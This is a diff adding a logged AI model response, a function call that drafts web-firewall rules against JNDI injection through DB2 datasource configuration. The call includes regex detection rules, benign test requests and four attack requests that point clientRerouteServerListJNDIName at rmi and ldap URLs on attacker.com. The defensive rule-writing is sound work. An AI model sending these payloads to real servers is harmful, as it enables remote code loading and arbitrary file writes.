@@ -1,0 +1,249 @@
+{
+ "request_sha256": "8ce6a18ca18271339e745880f0c798fc2ac45437ce19d9cfcd94f46fc6e1b19a",
+ "model_requested": "nvidia/nemotron-3-ultra-550b-a55b",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "role": "model",
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "command_injection",
+          "capability": "Attacker supplies a DB2 JDBC URL or extraParams containing a JNDI reference (rmi://, ldap://, etc.) that triggers AspectJWeaver deserialization and arbitrary file write on the server.",
+          "invariant": "DB2 datasource configuration must never contain JNDI protocol handlers (rmi, ldap, ldaps, iiop, corba) in any user-controlled parameter that becomes part of the JDBC URL.",
+          "attacker_inputs": "POST/PUT/PATCH to datasource configuration endpoint (likely /api/datasources or /api/v1/datasources) with JSON body containing type=db2 and either extraParams or jdbcUrl field containing JNDI parameters like clientRerouteServerListJNDIName=rmi://attacker.com/payload.",
+          "legitimate_traffic": "Authenticated users creating or updating DB2 datasources with normal JDBC parameters (host, port, database, schema, standard DB2 properties like currentSchema, securityMechanism, etc.). No JNDI protocols in any field.",
+          "surface_scope": "one_route",
+          "methods": [
+           "POST",
+           "PUT",
+           "PATCH"
+          ],
+          "input_locations": [
+           "json_body"
+          ],
+          "fix_kind": "validates_or_escapes_input"
+         },
+         "rules": [
+          {
+           "rationale": "The fix in Db2.java adds a blocklist for 'rmi' in the constructed JDBC URL (case-insensitive). This rule blocks the same capability at the edge: when creating/updating a DB2 datasource, reject any extraParams containing JNDI protocol schemes (rmi, ldap, ldaps, iiop, corba) which are the vectors for JNDI injection. The rule triggers only when type=db2 to avoid false positives on other datasource types.",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "route",
+           "path": "/api/datasources",
+           "more_paths": [
+            "/api/v1/datasources",
+            "/datasources"
+           ],
+           "conditions": [
+            {
+             "target": "ARGS:type",
+             "operator": "rx",
+             "value": "(?i)^db2$",
+             "transforms": [
+              "lowercase"
+             ]
+            },
+            {
+             "target": "ARGS:extraParams",
+             "operator": "rx",
+             "value": "(?i)(rmi|ldap|ldaps|iiop|corba)\\s*:",
+             "transforms": [
+              "lowercase",
+              "urlDecodeUni"
+             ]
+            }
+           ]
+          },
+          {
+           "rationale": "Some deployments may allow users to supply a full jdbcUrl directly. The same JNDI injection can be placed there. This rule blocks jdbcUrl fields containing JNDI protocol schemes when the datasource type is db2.",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "route",
+           "path": "/api/datasources",
+           "more_paths": [
+            "/api/v1/datasources",
+            "/datasources"
+           ],
+           "conditions": [
+            {
+             "target": "ARGS:type",
+             "operator": "rx",
+             "value": "(?i)^db2$",
+             "transforms": [
+              "lowercase"
+             ]
+            },
+            {
+             "target": "ARGS:jdbcUrl",
+             "operator": "rx",
+             "value": "(?i)(rmi|ldap|ldaps|iiop|corba)\\s*:",
+             "transforms": [
+              "lowercase",
+              "urlDecodeUni"
+             ]
+            }
+           ]
+          },
+          {
+           "rationale": "The DB2 JDBC parameter clientRerouteServerListJNDIName (and similar JNDI-related parameter names) are the specific vectors shown in the advisory. Block these parameter names appearing anywhere in the request when type=db2, regardless of which field they are in (extraParams, jdbcUrl, or even top-level).",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "route",
+           "path": "/api/datasources",
+           "more_paths": [
+            "/api/v1/datasources",
+            "/datasources"
+           ],
+           "conditions": [
+            {
+             "target": "ARGS:type",
+             "operator": "rx",
+             "value": "(?i)^db2$",
+             "transforms": [
+              "lowercase"
+             ]
+            },
+            {
+             "target": "ARGS_NAMES",
+             "operator": "rx",
+             "value": "(?i)jndi",
+             "transforms": [
+              "lowercase"
+             ]
+            }
+           ]
+          }
+         ],
+         "attack_examples": [
+          {
+           "method": "POST",
+           "target": "/api/datasources",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"type\":\"db2\",\"name\":\"test\",\"host\":\"127.0.0.1\",\"port\":50000,\"database\":\"BLUDB\",\"extraParams\":\"clientRerouteServerListJNDIName=rmi://attacker.com:1099/Exploit\""
+          },
+          {
+           "method": "POST",
+           "target": "/api/v1/datasources",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"type\":\"db2\",\"jdbcUrl\":\"jdbc:db2://127.0.0.1:50000/BLUDB:clientRerouteServerListJNDIName=ldap://attacker.com:1389/Exploit\""
+          },
+          {
+           "method": "PUT",
+           "target": "/api/datasources/1",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"type\":\"db2\",\"extraParams\":\"clientRerouteServerListJNDIName=ldaps://attacker.com:636/Exploit;otherParam=value\""
+          },
+          {
+           "method": "PATCH",
+           "target": "/datasources",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"type\":\"db2\",\"extraParams\":\"someParam=value&clientRerouteServerListJNDIName=iiop://attacker.com:5353/Exploit\""
+          }
+         ],
+         "benign_examples": [
+          {
+           "method": "POST",
+           "target": "/api/datasources",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"type\":\"db2\",\"name\":\"prod-db\",\"host\":\"db.example.com\",\"port\":50000,\"database\":\"PRODDB\",\"schema\":\"PUBLIC\",\"extraParams\":\"currentSchema=PUBLIC;securityMechanism=15\""
+          },
+          {
+           "method": "POST",
+           "target": "/api/v1/datasources",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"type\":\"db2\",\"jdbcUrl\":\"jdbc:db2://db.example.com:50000/PRODDB:currentSchema=PUBLIC;securityMechanism=15\""
+          },
+          {
+           "method": "PUT",
+           "target": "/api/datasources/42",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"type\":\"db2\",\"name\":\"test-db\",\"host\":\"localhost\",\"port\":50000,\"database\":\"TESTDB\",\"extraParams\":\"\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasources",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"type\":\"mysql\",\"name\":\"mysql-db\",\"host\":\"db.example.com\",\"port\":3306,\"database\":\"app\",\"extraParams\":\"useSSL=true\""
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasources",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"type\":\"db2\",\"name\":\"db with rmi in name\",\"host\":\"localhost\",\"port\":50000,\"database\":\"TEST\",\"extraParams\":\"currentSchema=PUBLIC\"}"
+          }
+         ]
+        },
+        "id": "call-337eb5bc-d62f-422e-818a-9710369a4193"
+       }
+      }
+     ]
+    }
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 7307,
+   "candidatesTokenCount": 4246,
+   "thoughtsTokenCount": 2508
+  },
+  "modelVersion": "nvidia/nemotron-3-ultra-550b-a55b"
+ }
+}
